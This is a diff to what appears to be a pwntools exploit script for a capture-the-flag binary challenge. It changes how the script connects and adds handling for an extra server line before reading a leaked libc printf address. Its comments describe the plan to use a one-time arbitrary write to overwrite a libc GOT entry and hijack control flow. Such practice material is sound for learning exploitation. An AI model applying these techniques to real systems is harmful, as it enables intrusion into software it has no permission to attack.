@@ -17,13 +17,13 @@ cmd = '''
     continue
 '''
 
-_option = {'run' : process(_path), 
-           'exp' : remote(add, port)}
+_option = {'run' : lambda: process(_path), 
+           'exp' : lambda: remote(add, port)}
 
 def conn():
     if(len(sys.argv) == 1):
         return gdb.debug(_path, cmd)
-    return _option[sys.argv[1]]
+    return _option[sys.argv[1]]()
 
 def p(_data):
     return p64(_data, endian = 'little')
@@ -50,7 +50,8 @@ def main():
     #This challenge give us a libc pointer to printf functions and 1 time write to anywhere.
     #My idea is that overwrite libc got to control program flow.
     libc.address = 0
-    chall.recvuntil(b'\n')
+    if(sys.argv[1:] == ['exp']): #the server sends one more line before the leak
+        chall.recvuntil(b'\n')
     libc.address = int(chall.recvuntil(b'\n')[:-1], 16) - libc.sym['printf']
 
     #Make program write more than 1 time
